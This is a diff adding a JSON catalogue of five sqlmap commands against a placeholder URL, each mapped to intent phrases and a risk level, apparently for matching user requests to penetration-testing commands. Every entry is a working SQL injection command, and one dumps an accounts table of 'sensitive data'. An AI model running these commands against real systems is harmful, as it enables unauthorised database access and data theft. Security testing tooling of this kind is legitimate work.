@@ -1,0 +1,61 @@
+[
+  {
+    "tool": "sqlmap",
+    "category": "db_enumeration",
+    "description": "Enumerate available databases",
+    "command": "sqlmap -u \"http://target.com/page.php?id=1\" --dbs",
+    "intent": [
+      "list databases",
+      "database enumeration",
+      "discover db names"
+    ],
+    "risk_level": "medium"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "db_enumeration",
+    "description": "List tables from selected database",
+    "command": "sqlmap -u \"http://target.com/page.php?id=1\" -D users --tables",
+    "intent": [
+      "enumerate tables",
+      "discover database tables"
+    ],
+    "risk_level": "medium"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "db_enumeration",
+    "description": "List columns from selected table",
+    "command": "sqlmap -u \"http://target.com/page.php?id=1\" -D users -T accounts --columns",
+    "intent": [
+      "enumerate columns",
+      "discover schema",
+      "analyze database structure"
+    ],
+    "risk_level": "medium"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "db_enumeration",
+    "description": "Dump contents of selected table",
+    "command": "sqlmap -u \"http://target.com/page.php?id=1\" -D users -T accounts --dump",
+    "intent": [
+      "dump database",
+      "extract records",
+      "retrieve sensitive data"
+    ],
+    "risk_level": "high"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "db_enumeration",
+    "description": "Retrieve current database user",
+    "command": "sqlmap -u \"http://target.com/page.php?id=1\" --current-user",
+    "intent": [
+      "identify db user",
+      "enumerate privileges",
+      "database fingerprinting"
+    ],
+    "risk_level": "medium"
+  }
+]
